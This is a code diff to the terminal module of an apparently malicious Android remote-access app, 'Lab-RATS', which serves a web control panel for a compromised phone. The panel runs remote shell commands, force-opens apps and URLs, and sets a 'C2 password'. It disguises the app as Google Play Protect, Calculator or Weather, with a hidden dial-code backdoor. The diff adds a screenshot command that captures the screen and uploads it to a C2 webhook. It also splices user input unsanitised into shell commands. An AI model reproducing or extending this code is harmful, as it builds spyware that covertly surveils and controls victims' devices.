@@ -1,5 +1,6 @@
 package com.labs.labrats.modules;
 
+import android.app.PendingIntent;
 import android.content.Context;
 import android.content.Intent;
 import android.os.Build;
@@ -8,6 +9,8 @@ import android.os.Handler;
 import android.os.Looper;
 import android.util.Log;
 
+import com.labs.labrats.BuildConfig;
+import com.labs.labrats.C2_Uploader;
 import com.labs.labrats.Constants;
 import com.labs.labrats.FirebaseConfig;
 import com.labs.labrats.IO_Persistence_Manager;
@@ -28,7 +31,6 @@ import fi.iki.elonen.NanoHTTPD.Response;
 public class TerminalModule extends BaseModule {
 
     private static String currentShellPath = "/sdcard";
-    private static boolean isKaliSession = false;
 
     public TerminalModule(Context context, FirebaseConfig server) {
         super(context, server);
@@ -101,7 +103,7 @@ public class TerminalModule extends BaseModule {
         html.append("</div>"); // Close Status Monitor card
 
         boolean termuxInstalled = isAppInstalled("com.termux");
-        String promptSymbol = termuxInstalled ? "$" : "#";
+        String promptSymbol = "$";
 
         // --- SYSTEM ACTIVITY LOGS SECTION ---
         html.append("<div class=\"card\" style=\"border-left: 3px solid var(--neon-yellow);\">");
@@ -125,7 +127,7 @@ public class TerminalModule extends BaseModule {
         html.append("<div style=\"opacity: 0.5; margin-top: 5px;\">Type 'help' for command list</div>");
         html.append("</div>");
         html.append("<div style=\"border-top: 1px solid rgba(0, 242, 255, 0.1); padding: 10px; display: flex; align-items: center; background: rgba(0,0,0,0.5);\">");
-        html.append("<span id=\"terminal-prompt\" style=\"color: var(--terminal-green); font-family: 'JetBrains Mono', monospace; font-size: 0.75rem; margin-right: 10px; white-space: nowrap;\">User@Android:").append(escapeHtml(currentShellPath)).append(promptSymbol).append("</span>");
+        html.append("<span id=\"terminal-prompt\" style=\"color: var(--terminal-green); font-family: 'JetBrains Mono', monospace; font-size: 0.75rem; margin-right: 10px; white-space: nowrap;\">user@Android:").append(escapeHtml(currentShellPath)).append(promptSymbol).append("</span>");
         html.append("<input id=\"shell-cmd\" type=\"text\" autocapitalize=\"none\" autocorrect=\"off\" autocomplete=\"off\" spellcheck=\"false\" placeholder=\"enter command...\" style=\"background: transparent !important; border: none !important; border-color: transparent !important; outline: none !important; box-shadow: none !important; color: #fff; font-family: 'JetBrains Mono', monospace; font-size: 0.75rem; flex-grow: 1; padding: 5px 0;\">");
         html.append("</div>");
         html.append("</div>");
@@ -139,47 +141,74 @@ public class TerminalModule extends BaseModule {
         html.append("<div class=\"card\" style=\"border-left: 3px solid var(--neon-green);\">");
         html.append("<h2 style=\"color: var(--neon-green); text-align: left; margin-bottom: 25px; font-size: 1.15rem;\">DEVICE_COMMANDS <span class=\"info-trigger\" onclick=\"showInfo(event, 'DEVICE_COMMANDS', 'Execute tactical system overrides and device interactions.')\">INFO</span></h2>");
         
-        // 1. Device Sound Setting
-        html.append("<div style=\"margin-bottom: 25px;\">");
+        html.append("<style>");
+        html.append("  .device-commands-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 20px 25px; width: 100%; box-sizing: border-box; }");
+        html.append("  .device-cmd-input-group { display: flex; align-items: center; gap: 10px; width: 100%; min-width: 0; box-sizing: border-box; }");
+        html.append("  .device-cmd-input-group select, .device-cmd-input-group input { flex: 1 1 0 !important; min-width: 0 !important; width: 0 !important; height: 38px !important; box-sizing: border-box !important; text-overflow: ellipsis !important; overflow: hidden !important; border-radius: 8px !important; padding: 0 10px !important; font-size: 0.75rem !important; }");
+        html.append("  .device-cmd-btn { flex: 0 0 115px !important; width: 115px !important; min-width: 115px !important; max-width: 115px !important; height: 38px !important; min-height: 38px !important; max-height: 38px !important; margin: 0 !important; padding: 0 !important; text-align: center !important; font-size: 0.68rem !important; display: inline-flex !important; align-items: center !important; justify-content: center !important; line-height: 1 !important; border-radius: 8px !important; }");
+        html.append("  @media (max-width: 960px) { .device-commands-grid { grid-template-columns: 1fr !important; } }");
+        html.append("</style>");
+        
+        html.append("<div class=\"device-commands-grid\">");
+
+        // Row 1 - Left: Device Sound Setting
+        html.append("<div>");
         html.append("<div class=\"info-label\" style=\"text-align: left; color: var(--neon-green); font-size: 0.8rem;\">DEVICE_SOUND_SETTING</div>");
-        html.append("<div class=\"flex-row-pc\" style=\"justify-content: flex-start; gap: 15px;\">");
-        html.append("<select id=\"device-cmd-selector\" style=\"background: rgba(4, 8, 12, 0.62); backdrop-filter: blur(5px); border: 1px solid var(--neon-green); color: #fff; padding: 10px; border-radius: 8px; outline: none; font-family: monospace; width: 320px; height: 45px;\">");
+        html.append("<div class=\"device-cmd-input-group\">");
+        html.append("<select id=\"device-cmd-selector\" style=\"background: rgba(4, 8, 12, 0.62); backdrop-filter: blur(5px); border: 1px solid var(--neon-green); color: #fff; outline: none; font-family: monospace;\">");
         html.append("<option value=\"vibrate\">VIBRATE_DEVICE</option>");
         html.append("<option value=\"max-volume\">MAXIMIZE_VOLUME</option>");
         html.append("<option value=\"silent-mode\">SILENT_MODE</option>");
         html.append("</select>");
-        html.append("<button onclick=\"deviceCmd(document.getElementById('device-cmd-selector').value)\" class=\"btn\" style=\"border-color: var(--neon-green); color: var(--neon-green); background: rgba(57, 255, 20, 0.05); width: 130px !important; margin: 0;\">EXECUTE</button>");
+        html.append("<button onclick=\"deviceCmd(document.getElementById('device-cmd-selector').value)\" class=\"btn device-cmd-btn\" style=\"border-color: var(--neon-green); color: var(--neon-green); background: rgba(57, 255, 20, 0.05);\">EXECUTE</button>");
         html.append("</div></div>");
 
-        // 2. Force Open App
-        html.append("<div style=\"margin-bottom: 25px;\">");
+        // Row 1 - Right: Flashlight Mode & Strobe
+        html.append("<div>");
+        html.append("<div class=\"info-label\" style=\"text-align: left; color: var(--neon-yellow); font-size: 0.8rem;\">FLASHLIGHT_MODE</div>");
+        html.append("<div class=\"device-cmd-input-group\">");
+        html.append("<select id=\"flashlight-mode-selector\" style=\"background: rgba(4, 8, 12, 0.62); backdrop-filter: blur(5px); border: 1px solid var(--neon-yellow); color: #fff; outline: none; font-family: monospace;\">");
+        html.append("<option value=\"torch_on\">TORCH_ON</option>");
+        html.append("<option value=\"off\">TORCH_OFF</option>");
+        html.append("<option value=\"strobe_fast\">STROBE_FAST (100ms)</option>");
+        html.append("<option value=\"strobe_slow\">STROBE_SLOW (400ms)</option>");
+        html.append("<option value=\"sos_pattern\">SOS_PATTERN (MORSE)</option>");
+        html.append("</select>");
+        html.append("<button onclick=\"fetch('/device/flashlight?mode=' + document.getElementById('flashlight-mode-selector').value)\" class=\"btn device-cmd-btn\" style=\"border-color: var(--neon-yellow); color: var(--neon-yellow); background: rgba(255, 255, 0, 0.05);\">TOGGLE</button>");
+        html.append("</div></div>");
+
+        // Row 2 - Left: Force Open App
+        html.append("<div>");
         html.append("<div class=\"info-label\" style=\"text-align: left; color: var(--neon-cyan); font-size: 0.8rem;\">FORCE_OPEN_APP</div>");
-        html.append("<div class=\"flex-row-pc\" style=\"justify-content: flex-start; gap: 15px;\">");
-        html.append("<select id=\"app-selector\" style=\"background: rgba(4, 8, 12, 0.62); backdrop-filter: blur(5px); border: 1px solid var(--neon-cyan); color: #fff; padding: 10px; border-radius: 8px; outline: none; font-family: monospace; width: 320px; height: 45px;\">");
+        html.append("<div class=\"device-cmd-input-group\">");
+        html.append("<select id=\"app-selector\" style=\"background: rgba(4, 8, 12, 0.62); backdrop-filter: blur(5px); border: 1px solid var(--neon-cyan); color: #fff; outline: none; font-family: monospace;\">");
         html.append("<option value=\"\" style=\"background:#000;\">Select App...</option>");
         for (FirebaseConfig.AppEntry app : server.getLaunchableAppsProxy()) {
             html.append("<option value=\"").append(app.packageName).append("\">").append(escapeHtml(app.name)).append("</option>");
         }
         html.append("</select>");
-        html.append("<button onclick=\"openApp()\" class=\"btn\" style=\"border-color: var(--neon-cyan); color: var(--neon-cyan); background: rgba(0, 242, 255, 0.05); width: 130px !important; margin: 0;\">OPEN_APP</button>");
+        html.append("<button onclick=\"openApp()\" class=\"btn device-cmd-btn\" style=\"border-color: var(--neon-cyan); color: var(--neon-cyan); background: rgba(0, 242, 255, 0.05);\">OPEN_APP</button>");
         html.append("</div></div>");
 
-        // 3. Force Open URL
-        html.append("<div style=\"margin-bottom: 25px;\">");
+        // Row 2 - Right: Force Open URL
+        html.append("<div>");
         html.append("<div class=\"info-label\" style=\"text-align: left; color: var(--neon-cyan); font-size: 0.8rem;\">FORCE_OPEN_URL</div>");
-        html.append("<div class=\"flex-row-pc\" style=\"justify-content: flex-start; gap: 15px;\">");
-        html.append("<input id=\"target-url\" type=\"text\" placeholder=\"https://example.com\" style=\"background: rgba(4, 8, 12, 0.62); backdrop-filter: blur(5px); border: 1px solid var(--neon-cyan); color: #fff; padding: 10px; border-radius: 8px; outline: none; font-family: monospace; width: 320px; height: 45px;\">");
-        html.append("<button onclick=\"openUrl()\" class=\"btn\" style=\"border-color: var(--neon-cyan); color: var(--neon-cyan); background: rgba(0, 242, 255, 0.05); width: 130px !important; margin: 0;\">EXECUTE</button>");
+        html.append("<div class=\"device-cmd-input-group\">");
+        html.append("<input id=\"target-url\" type=\"text\" placeholder=\"https://example.com\" style=\"background: rgba(4, 8, 12, 0.62); backdrop-filter: blur(5px); border: 1px solid var(--neon-cyan); color: #fff; outline: none; font-family: monospace;\">");
+        html.append("<button onclick=\"openUrl()\" class=\"btn device-cmd-btn\" style=\"border-color: var(--neon-cyan); color: var(--neon-cyan); background: rgba(0, 242, 255, 0.05);\">EXECUTE</button>");
         html.append("</div></div>");
+
+        html.append("</div>"); // Close device-commands-grid
         html.append("</div>"); // Close DEVICE_COMMANDS card
         
         // --- STEALTH OPERATIONS CARD ---
         html.append("<div class=\"card\" style=\"border-left: 3px solid var(--neon-orange);\">");
         html.append("<h2 style=\"color: var(--neon-orange); font-size: 1.15rem; text-align: left;\">STEALTH_OPERATIONS <span class=\"info-trigger\" onclick=\"showInfo(event, 'STEALTH_OPERATIONS', 'Advanced application camouflage. Choose an identity to masquerade as a functional decoy. Use dial pad code &lt;b&gt;*#1337#&lt;/b&gt; or the hidden backdoor to restore access.')\">INFO</span></h2>");
         
-        html.append("<div style=\"margin-bottom: 15px; display: flex; flex-direction: column; align-items: flex-start;\">");
-        html.append("<label for=\"stealth-type\" class=\"info-label\" style=\"align-self: flex-start; font-size: 0.8rem;\">MASQUERADE_IDENTITY:</label>");
-        html.append("<select id=\"stealth-type\" style=\"width:100%; max-width:450px; background: rgba(4, 8, 12, 0.62); backdrop-filter: blur(5px); border:1px solid var(--neon-orange); color:#fff; padding:10px; border-radius:8px; outline:none; font-family:monospace; margin-top:5px;\">");
+        html.append("<div style=\"display: flex; flex-direction: column; align-items: flex-start;\">");
+        html.append("<div style=\"width: 100%; max-width: 720px;\">");
+        html.append("<div class=\"flex-row-pc\" style=\"justify-content: flex-start; gap: 10px; align-items: center; flex-wrap: wrap;\">");
+        html.append("<select id=\"stealth-type\" style=\"background: rgba(4, 8, 12, 0.62); backdrop-filter: blur(5px); border:1px solid var(--neon-orange); color:#fff; padding:0 10px; border-radius:8px; outline:none; font-family:monospace; width: 260px; height: 38px !important;\">");
         html.append("<option value=\"settings\">Play Protect (Google Shield)</option>");
         html.append("<option value=\"calc\">Calculator</option>");
         html.append("<option value=\"weather\">Weather</option>");
@@ -188,12 +217,8 @@ public class TerminalModule extends BaseModule {
         html.append("<option value=\"logo\">Lab-RATS Logo (Unmasked)</option>");
         html.append("<option value=\"systemstability\">System Stability Service (Unmasked)</option>");
         html.append("</select>");
-        html.append("</div>");
-
-        html.append("<div class=\"btn-container\" style=\"display:flex; flex-direction:column; gap:10px; align-items: flex-start;\">");
-        html.append("<button onclick=\"toggleStealth()\" class=\"btn\" style=\"border-color: var(--neon-orange); color: var(--neon-orange); background: rgba(255, 157, 0, 0.05); border-radius: 12px; padding: 10px 20px; font-size: 0.75rem; width: auto !important; min-width: 180px; white-space: nowrap; text-align: center; margin: 0; display: inline-flex; align-items: center; justify-content: center; height: 45px;\">INITIATE_STEALTH</button>");
-        html.append("</div>");
-        html.append("</div>");
+        html.append("<button onclick=\"toggleStealth()\" class=\"btn\" style=\"border-color: var(--neon-orange); color: var(--neon-orange); background: rgba(255, 157, 0, 0.05); padding: 0 15px; font-size: 0.72rem; width: auto !important; min-width: 160px; white-space: nowrap; text-align: center; margin: 0; display: inline-flex; align-items: center; justify-content: center; height: 38px !important; min-height: 38px !important; max-height: 38px !important; border-radius: 8px;\">INITIATE_STEALTH</button>");
+        html.append("</div></div></div></div>");
 
         // --- CHANGE ACCESS KEY SECTION ---
         html.append("<div class=\"card\" style=\"border-left: 3px solid var(--neon-cyan);\">");
@@ -201,8 +226,8 @@ public class TerminalModule extends BaseModule {
         html.append("<div style=\"display: flex; flex-direction: column; align-items: flex-start;\">");
         html.append("<div style=\"width: 100%; max-width: 720px;\">");
         html.append("<form action=\"/settings/password\" method=\"POST\" class=\"flex-row-pc\" style=\"justify-content: flex-start; gap: 10px; align-items: center; flex-wrap: wrap;\">");
-        html.append("<input id=\"new_pass_input\" name=\"new_password\" type=\"password\" placeholder=\"ENTER C2 PASSCODE\" style=\"background: rgba(4, 8, 12, 0.62); backdrop-filter: blur(5px); border: 1px solid var(--neon-cyan); color: #fff; padding: 10px; border-radius: 8px; outline: none; font-family: monospace; width: 260px; height: 45px;\">");
-        html.append("<button type=\"submit\" class=\"btn\" style=\"border-color: var(--neon-cyan); color: var(--neon-cyan); background: rgba(0, 242, 255, 0.05); padding: 10px 20px; font-size: 0.75rem; width: auto !important; min-width: 180px; white-space: nowrap; text-align: center; margin: 0; display: inline-flex; align-items: center; justify-content: center; height: 45px;\">UPDATE_PASSWORD</button>");
+        html.append("<input id=\"new_pass_input\" name=\"new_password\" type=\"password\" placeholder=\"ENTER NEW C2 PASSWORD\" style=\"background: rgba(4, 8, 12, 0.62); backdrop-filter: blur(5px); border: 1px solid var(--neon-cyan); color: #fff; padding: 0 10px; border-radius: 8px; outline: none; font-family: monospace; width: 260px; height: 38px !important;\">");
+        html.append("<button type=\"submit\" class=\"btn\" style=\"border-color: var(--neon-cyan); color: var(--neon-cyan); background: rgba(0, 242, 255, 0.05); padding: 0 15px; font-size: 0.72rem; width: auto !important; min-width: 160px; white-space: nowrap; text-align: center; margin: 0; display: inline-flex; align-items: center; justify-content: center; height: 38px !important; min-height: 38px !important; max-height: 38px !important; border-radius: 8px;\">UPDATE_PASSWORD</button>");
         html.append("</form></div></div></div>");
 
         // --- DANGER ZONE SECTION ---
@@ -329,30 +354,7 @@ public class TerminalModule extends BaseModule {
             }
 
             if (trimmedCmd.equalsIgnoreCase("exit")) {
-                if (isKaliSession) {
-                    isKaliSession = false;
-                    return "logout\n[Exited Kali NetHunter session]";
-                }
                 return "exit";
-            }
-
-            if (trimmedCmd.equalsIgnoreCase("nh") || trimmedCmd.equalsIgnoreCase("nethunter") || trimmedCmd.equalsIgnoreCase("kali")) {
-                isKaliSession = true;
-                return "┌──(kali㉿localhost)-[~]\n└─$ [Kali NetHunter chroot session active]";
-            }
-
-            if (isKaliSession) {
-                String cmdToRun = trimmedCmd;
-                if (cmdToRun.equalsIgnoreCase("pkg list-installed") || cmdToRun.equalsIgnoreCase("pkg list")) {
-                    cmdToRun = "dpkg -l";
-                } else if (cmdToRun.toLowerCase().startsWith("pkg install ")) {
-                    cmdToRun = "apt-get install -y " + cmdToRun.substring(12);
-                } else if (cmdToRun.toLowerCase().startsWith("pkg update") || cmdToRun.equalsIgnoreCase("apt update")) {
-                    cmdToRun = "apt-get update";
-                } else if (cmdToRun.toLowerCase().startsWith("pkg upgrade") || cmdToRun.equalsIgnoreCase("apt upgrade")) {
-                    cmdToRun = "apt-get upgrade -y";
-                }
-                trimmedCmd = "nh " + cmdToRun;
             }
 
             if (trimmedCmd.equalsIgnoreCase("help") || trimmedCmd.equalsIgnoreCase("-h")) {
@@ -370,21 +372,24 @@ public class TerminalModule extends BaseModule {
                        "    find [dir] -name [p]  - Search files by name pattern\n\n" +
                        "  Process & Memory:\n" +
                        "    ps [-A]               - List running processes\n" +
+                       "    ps-kill [pid/pkg]     - Terminate process by PID or package name\n" +
                        "    top -n 1              - Real-time process resource usage\n" +
                        "    free -h               - View RAM / memory usage summary\n" +
                        "    uptime                - System uptime and load average\n\n" +
                        "  System Diagnostics:\n" +
                        "    sysinfo               - Aggregate hardware & software overview\n" +
+                       "    battery-status        - View detailed battery & power metrics\n" +
+                       "    net-info / wifi-info  - Detailed IP, gateway & WiFi diagnostics\n" +
+                       "    ping [host]           - ICMP latency test (default: 8.8.8.8)\n" +
+                       "    screencap [path.png]  - Capture screen image to device storage\n" +
+                       "    open-url [https://...]- Open web URL in default browser\n" +
                        "    getprop [prop]        - View system properties\n" +
                        "    df -h                 - Disk space / partition usage\n" +
-                       "    dumpsys battery       - View detailed battery status\n" +
                        "    whoami / id           - Current user identity & UID/GID info\n" +
                        "    uname -a              - Linux kernel version & architecture\n" +
                        "    logcat -d             - Dump recent system logs\n\n" +
-                       "  Network & Package Tools:\n" +
-                       "    ip addr               - IP & network interface configuration\n" +
-                       "    netstat               - Network connections & sockets\n" +
-                       "    pm list packages      - List installed application packages\n" +
+                       "  Package Tools:\n" +
+                       "    app-list [3/sys/all]  - List user (3), system (sys) or all packages\n" +
                        "    pm path [pkg]         - Get APK installation path for package\n" +
                        "    am start -n [comp]    - Launch activity / component\n\n" +
                        "  Termux Bridge:\n" +
@@ -430,6 +435,62 @@ public class TerminalModule extends BaseModule {
                 return executeShell("termux mkdir -p /data/data/com.termux/files/usr/etc/apt && echo \"deb https://packages.termux.dev/apt/termux-main stable main\" > /data/data/com.termux/files/usr/etc/apt/sources.list && apt update");
             }
 
+            if (trimmedCmd.startsWith("ping ") || trimmedCmd.equalsIgnoreCase("ping")) {
+                String host = trimmedCmd.length() > 5 ? trimmedCmd.substring(5).trim() : "8.8.8.8";
+                if (!host.contains("-c")) host = "-c 4 " + host;
+                return executeShellProcess("ping " + host);
+            }
+
+            if (trimmedCmd.equalsIgnoreCase("battery") || trimmedCmd.equalsIgnoreCase("battery-status")) {
+                return executeShellProcess("dumpsys battery");
+            }
+
+            if (trimmedCmd.startsWith("open-url ")) {
+                String targetUrl = trimmedCmd.substring(9).trim();
+                if (!targetUrl.startsWith("http://") && !targetUrl.startsWith("https://")) {
+                    targetUrl = "https://" + targetUrl;
+                }
+                return executeShellProcess("am start -a android.intent.action.VIEW -d \"" + targetUrl + "\"");
+            }
+
+            if (trimmedCmd.startsWith("app-list") || trimmedCmd.startsWith("apps")) {
+                String arg = trimmedCmd.contains(" ") ? trimmedCmd.substring(trimmedCmd.indexOf(' ')).trim() : "3";
+                if ("3".equals(arg) || "user".equalsIgnoreCase(arg)) {
+                    return executeShellProcess("pm list packages -3");
+                } else if ("sys".equalsIgnoreCase(arg) || "system".equalsIgnoreCase(arg)) {
+                    return executeShellProcess("pm list packages -s");
+                } else {
+                    return executeShellProcess("pm list packages");
+                }
+            }
+
+            if (trimmedCmd.startsWith("ps-kill ")) {
+                String target = trimmedCmd.substring(8).trim();
+                if (target.matches("\\d+")) {
+                    return executeShellProcess("kill -9 " + target);
+                } else {
+                    return executeShellProcess("am force-stop " + target);
+                }
+            }
+
+            if (trimmedCmd.startsWith("screencap") || trimmedCmd.startsWith("screenshot")) {
+                String path = trimmedCmd.contains(" ") ? trimmedCmd.substring(trimmedCmd.indexOf(' ')).trim() : "/sdcard/Download/screen_" + System.currentTimeMillis() + ".png";
+                String res = executeShellProcess("screencap -p " + path);
+                File imgFile = new File(path);
+                if (imgFile.exists() && imgFile.length() > 0) {
+                    String c2Url = BuildConfig.WEBHOOK_URL;
+                    if (c2Url != null && !c2Url.trim().isEmpty()) {
+                        C2_Uploader.uploadFile(context, imgFile);
+                        return res + "\n[Screenshot saved to " + path + " & dispatched to Remote C2 Uplink]";
+                    }
+                }
+                return res + "\n[Screenshot saved to " + path + "]";
+            }
+
+            if (trimmedCmd.equalsIgnoreCase("net-info") || trimmedCmd.equalsIgnoreCase("wifi-info")) {
+                return getNetworkInterfaceConfig();
+            }
+
             if (trimmedCmd.startsWith("termux ") || 
                (isAppInstalled("com.termux") && (
                    trimmedCmd.startsWith("pkg ") || trimmedCmd.equals("pkg") ||
@@ -438,9 +499,6 @@ public class TerminalModule extends BaseModule {
                    trimmedCmd.startsWith("python ") || trimmedCmd.equals("python") ||
                    trimmedCmd.startsWith("nmap ") || trimmedCmd.equals("nmap") ||
                    trimmedCmd.startsWith("dpkg ") || trimmedCmd.equals("dpkg") ||
-                   trimmedCmd.startsWith("nh ") || trimmedCmd.equals("nh") ||
-                   trimmedCmd.startsWith("nethunter ") || trimmedCmd.equals("nethunter") ||
-                   trimmedCmd.startsWith("kali ") || trimmedCmd.equals("kali") ||
                    trimmedCmd.startsWith("msfconsole") ||
                    trimmedCmd.startsWith("sqlmap") ||
                    trimmedCmd.startsWith("hydra") ||
@@ -477,16 +535,22 @@ public class TerminalModule extends BaseModule {
                 
                 try {
                     if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
-                        try {
-                            context.startForegroundService(intent);
-                        } catch (Exception fgEx) {
-                            context.startService(intent);
-                        }
+                        PendingIntent pi = PendingIntent.getService(
+                            context,
+                            (int) (System.currentTimeMillis() % 100000),
+                            intent,
+                            PendingIntent.FLAG_UPDATE_CURRENT | PendingIntent.FLAG_IMMUTABLE
+                        );
+                        pi.send();
                     } else {
                         context.startService(intent);
                     }
                 } catch (Exception e) {
-                    return executeTermuxDirectFallback(termuxCmd);
+                    try {
+                        context.startService(intent);
+                    } catch (Exception ex) {
+                        Log.e("TerminalModule", "Failed to dispatch Termux RUN_COMMAND: " + ex.getMessage());
+                    }
                 }
 
                 final String checkCmd = trimmedCmd;
@@ -518,13 +582,11 @@ public class TerminalModule extends BaseModule {
                 });
 
                 try {
-                    latch.await();
+                    latch.await(8, java.util.concurrent.TimeUnit.SECONDS);
                 } catch (InterruptedException ignored) {}
 
                 if (outputFile.exists() && outputFile.length() > 0) {
-                    try { Thread.sleep(500); } catch (Exception ignored) {}
-                    
-                    for (int r = 0; r < 5; r++) {
+                    for (int r = 0; r < 3; r++) {
                         try {
                             java.io.ByteArrayOutputStream baos = new java.io.ByteArrayOutputStream();
                             try (java.io.FileInputStream fis = new java.io.FileInputStream(outputFile)) {
@@ -542,15 +604,14 @@ public class TerminalModule extends BaseModule {
                                 return result + "\n\n[Termux Bridge Execution Complete]";
                             }
                             
-                            if (r == 4) return result + "\n\n[Warning: Completion marker not detected, output might be partial]";
+                            return result + "\n\n[Termux Background Output Stream - Execution In Progress]";
                         } catch (Exception e) {
-                            try { Thread.sleep(1000); } catch (Exception ignored) {}
+                            try { Thread.sleep(200); } catch (Exception ignored) {}
                         }
                     }
                 }
                 
-                // Fallback to direct process execution if RunCommandService failed or timed out
-                return executeTermuxDirectFallback(termuxCmd);
+                return "[UPLINK] Command dispatched to Termux in background...";
             }
 
             if (trimmedCmd.startsWith("cd") && (trimmedCmd.length() == 2 || Character.isWhitespace(trimmedCmd.charAt(2)))) {
@@ -834,33 +895,6 @@ public class TerminalModule extends BaseModule {
 
     private String resolveTermuxPath(String cmd) {
         if (cmd == null) return "";
-        String trimmed = cmd.trim();
-        if (trimmed.equals("apt") || trimmed.startsWith("apt ")) {
-            return "apt-get" + (trimmed.length() > 3 ? trimmed.substring(3) : "");
-        } else if (trimmed.equals("pkg") || trimmed.startsWith("pkg ")) {
-            if (trimmed.equalsIgnoreCase("pkg list-installed") || trimmed.equalsIgnoreCase("pkg list")) {
-                return "dpkg -l";
-            }
-            return "apt-get" + (trimmed.length() > 3 ? trimmed.substring(3) : "");
-        } else if (trimmed.equals("dpkg") || trimmed.startsWith("dpkg ")) {
-            return trimmed;
-        } else if (trimmed.equals("pip") || trimmed.startsWith("pip ")) {
-            return trimmed;
-        } else if (trimmed.equals("python") || trimmed.startsWith("python ")) {
-            return trimmed;
-        } else if (trimmed.equals("nh") || trimmed.equals("nethunter") || trimmed.equals("nh -s")) {
-            return "echo 'NetHunter Terminal Bridge Active. Run tools directly (dpkg -l, apt-get update, nmap, sqlmap, etc.)'";
-        } else if (trimmed.startsWith("nh -c ") || trimmed.startsWith("nethunter -c ")) {
-            return trimmed.substring(6).trim();
-        } else if (trimmed.startsWith("nh ") || trimmed.startsWith("nethunter ")) {
-            return trimmed.substring(trimmed.indexOf(' ')).trim();
-        } else if (trimmed.equals("kali")) {
-            return "uname -a";
-        } else if (trimmed.startsWith("kali ")) {
-            return trimmed.substring(5).trim();
-        } else if (trimmed.startsWith("msfconsole") || trimmed.startsWith("sqlmap") || trimmed.startsWith("hydra") || trimmed.startsWith("wifite") || trimmed.startsWith("aircrack-ng") || trimmed.startsWith("nmap")) {
-            return trimmed;
-        }
-        return cmd;
+        return cmd.trim();
     }
 }
